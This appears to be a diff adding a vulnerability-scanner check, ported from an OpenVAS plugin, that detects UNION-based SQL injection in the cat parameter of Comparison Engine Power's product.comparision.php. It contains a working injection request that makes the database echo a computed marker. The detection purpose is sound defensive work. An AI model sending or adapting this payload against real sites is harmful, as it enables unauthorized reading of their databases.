@@ -1,0 +1,115 @@
+# Comparison Engine Power product.comparision.php cat SQL injection (no CVE)
+#
+# product.comparision.php pastes the raw `cat` GET value into a 5-column product SELECT and prints
+# column 2. A UNION ALL SELECT appended to a non-matching category therefore puts attacker-chosen
+# values into the page. Probed in /comparisonengine, /compare and the web root.
+#
+# Differences from the source NASL, all deliberate:
+#   - proof is a database-computed product of two random numbers
+#     (CONCAT(0x4e4f43544953,<a>*<b>,0x454e44) in the printed column), which appears
+#     nowhere in the request, instead of the fixed hex string "SQL-Injection-Test"
+#     that any page echoing the URL would show;
+#   - the query selects no table (the NASL reads daype_users_tb, which makes the proof depend on
+#     that table holding a row), and the web root is probed as well as the two named directories.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_comparison_engine_sql_injection.nasl
+# (GPL-2.0-only).
+uid: 0e5244fe-5d6b-43a8-8c02-e3d81a5a8120
+name: "Comparison Engine Power product.comparision.php SQL Injection"
+description: |
+  Tests Comparison Engine Power 1.0 for SQL injection in the cat parameter of
+  product.comparision.php. In /comparisonengine, /compare and the web root, once product.comparision.php answers with HTTP 200,
+  the feed requests it with a non-matching category followed by a UNION ALL SELECT that has
+  the database compute the product of two random numbers framed by a NOCTIS marker in
+  one of the five columns. The marker with the correct product in the page confirms that
+  the database ran the injected query; the product is not part of the request, so a page
+  that only echoes the URL is not reported. No table row is read and nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [comparison-engine-power, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# OpenVAS/Greenbone NASL 2009/gb_comparison_engine_sql_injection.nasl (GPL-2.0-only)
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-marker
+    action: script
+    code: '"NOCTIS" + (m.a * m.b) + "END"'
+    store_as: marker
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  # ── Loop group: every step below runs once per candidate install dir ─────
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/comparisonengine", "/compare", ""]
+      var: dir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  # The page must exist (NASL precondition).
+  - id: exists
+    action: http_request
+    method: GET
+    path: "{{dir}}/product.comparision.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: gate
+    action: script
+    code: 'page.status == 200'
+    store_as: present
+
+  # cat = null union all select 1,CONCAT(0x4e4f43544953,<a>*<b>,0x454e44),3,4,5-- -  (name=GSM)
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/product.comparision.php?cat=null%20union%20all%20select%201,CONCAT(0x4e4f43544953,{{m.a}}*{{m.b}},0x454e44),3,4,5--%20-&name=GSM"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: "present == true && proof == \"\""
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      if proof != "" { proof }
+      else if present == true && type_of(inj.body) == "string" && stridx(inj.body, marker) >= 0 { marker }
+      else { "" }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: "^NOCTIS[0-9]+END$"
+    on_match:
+      finding:
+        title: "Comparison Engine Power product.comparision.php SQL Injection"
+        description: "A GET request to product.comparision.php with a UNION SELECT appended to the cat value made the database compute the product of two random numbers, which came back in the page. Any query the database user may run can be injected the same way."
+        remediation: "Comparison Engine Power has no fixed release. Remove the application or restrict access to it, or escape the cat parameter to an integer before it is used in the query."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/product.comparision.php?cat=null union all select ... CONCAT(0x4e4f43544953,{{m.a}}*{{m.b}},0x454e44) returned the database-computed marker {{proof}}"
+      stop: true
